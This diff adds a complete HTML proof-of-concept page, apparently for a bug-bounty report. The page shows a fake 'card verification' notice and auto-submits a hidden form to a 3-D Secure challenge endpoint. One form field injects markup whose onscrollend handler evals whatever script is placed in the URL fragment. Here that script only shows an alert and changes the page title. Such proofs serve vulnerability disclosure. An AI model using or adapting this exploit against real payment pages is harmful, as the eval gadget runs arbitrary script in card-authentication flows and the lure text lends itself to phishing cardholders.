@@ -1,0 +1,33 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>XSS POC by @nvk0x</title>
+<style>
+  body { font-family: Arial, sans-serif; background:#f4f6f8; margin:0; padding:60px; }
+  .card { max-width:560px; margin:0 auto; background:#fff; border-radius:8px; padding:32px; box-shadow:0 2px 12px rgba(0,0,0,.12); }
+  h1 { margin-top:0; color:#1a1a1a; }
+  p { color:#444; line-height:1.5; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>H1 POC</h1>
+  <p>Please wait while we complete your card verification.</p>
+</div>
+<form id="ff" method="POST"
+      action="https://merchantacsstag.cardinalcommerce.com/MerchantACSWeb/creq.jsp#alert%28%27XSS%20on%20%27%2Bdocument.domain%29%3Bdocument.title%3D%27XSS_PWNED%27%3B">
+  <input name="challengeDataEntry" value="1234">
+  <input name="acsTransId" id="acsTransId" value="8f1bc5da-25ec-4a08-a7c8-748c69ed2bf5">
+  <input name="threeDSSessionData"
+         value="M'><img name=cResForm><select size=2 onscrollend=eval?.(decodeURIComponent(location.hash.slice(1)))><option>1</option><option>2</option><option selected>3</option></select>">
+</form>
+<script>
+(function () {
+  var fresh = new URLSearchParams(location.search).get("t");
+  if (fresh) document.getElementById("acsTransId").value = fresh;
+  document.getElementById("ff").submit();
+})();
+</script>
+</body>
+</html>
